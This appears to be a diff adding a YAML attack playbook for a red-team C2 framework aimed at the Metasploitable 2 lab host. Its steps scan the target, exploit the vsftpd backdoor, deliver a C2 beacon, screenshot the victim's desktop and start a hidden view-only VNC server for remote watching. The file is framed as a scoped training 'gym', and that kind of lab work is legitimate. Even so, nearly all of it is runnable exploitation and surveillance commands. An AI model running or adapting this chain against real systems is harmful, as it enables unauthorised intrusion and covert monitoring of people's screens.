@@ -1,0 +1,104 @@
+name: gym_metasploitable_ms2_desktop_vnc
+version: 1
+description: 'Metasploitable 2: watch the desktop of the beacon host end to end.
+  Opens the vsftpd foothold, delivers the BlackSandBeacon, runs the
+  desktop_vnc_linux BOF snap (T1113) and arms the detached RFB view-only
+  VNC server (T1021.005) so the operator connects with vncviewer. All
+  traffic stays inside the authorized scope (scope add <target-ip> before
+  running; the VNC port only ever opens on the in-scope beacon host).
+  Requires client_target (modern Linux userland; metasploitable2 is i386)
+  and the C2 running (python3 lazyc2.py). Windows beacons use
+  gym_winbox_desktop_vnc instead.'
+enabled: true
+extends: gym_metasploitable_ms2_beacon_bofs
+tags:
+- gym
+- metasploitable2
+- beacon
+- bof
+- desktop
+- vnc
+- collection
+platforms:
+- linux
+defaults:
+  exploit: vsftpd_backdoor
+  vuln: ms2_beacon_bofs
+  port: '21'
+  client: blacksandbeacon
+  client_target: ''
+  vnc_port: '5900'
+  snap_scale: '35'
+steps:
+- id: scope
+  phase: recon
+  description: Bind the gym target and authorize it in the scope guard.
+  run: assign target {target}
+- id: scope_add
+  phase: recon
+  description: Authorize the target IP so the whole desktop campaign stays in scope.
+  run: scope add {target}
+- id: scan
+  phase: recon
+  description: Scan once and reuse the XML on later runs.
+  run: lazynmap {target}
+  skip_if_exists: sessions/scan_{target}.nmap.xml
+  timeout: 900
+- id: exploit
+  phase: exploit
+  description: Open the vsftpd backdoor session through the atomic exploit bridge.
+  run: python3 modules/atomic_exploit_bridge.py run --id {exploit} --rhost {target}
+    --lhost {lhost} --lport {lport} --port {port} --feed
+  timeout: 180
+  continue_on_error: false
+  sinks:
+  - world_model
+  - killchain
+  - intel_graph
+  - attack_graph
+  - c2_surfaces
+  - objectives
+  - report
+- id: deliver_beacon
+  phase: c2
+  description: Stage the lazyaddon client, push the beacon over the foothold and wait for its first check-in.
+  run: bof_deploy {client} {client_target} --wait 45
+  when: client_target
+  capture: beacon_checkin
+  capture_regex: 'checked in: (?P<beacon_client_id>[A-Za-z0-9_-]+)'
+  timeout: 240
+- id: desktop_snap
+  phase: collection
+  description: Capture the target desktop through the beacon (T1113, grayscale RLE artefact saved under sessions/screenshots/).
+  run: bof_desktop {beacon_client_id} snap {snap_scale} --wait 40
+  when: beacon_client_id
+  timeout: 120
+- id: desktop_serve
+  phase: collection
+  description: Arm the detached view-only RFB server on the beacon host (T1021.005); connect with vncviewer.
+  run: bof_desktop {beacon_client_id} serve {vnc_port} --wait 40
+  when: beacon_client_id
+  timeout: 120
+- id: results
+  phase: report
+  description: Show the BOF history for the desktop runs.
+  run: bof_results {beacon_client_id} 5
+  when: beacon_client_id
+  continue_on_error: true
+- id: desktop_stop
+  phase: report
+  description: Signal the detached VNC server down (blue team sees the pid file cleanup).
+  run: bof_desktop {beacon_client_id} stop --wait 30
+  when: beacon_client_id
+  timeout: 90
+  continue_on_error: true
+- id: sync
+  phase: report
+  description: Mirror the loop graphs into world model and objectives.
+  run: lazy_sync
+  continue_on_error: true
+- id: session
+  phase: report
+  description: Refresh the C2 session report.
+  run: create_session_json
+  continue_on_error: true
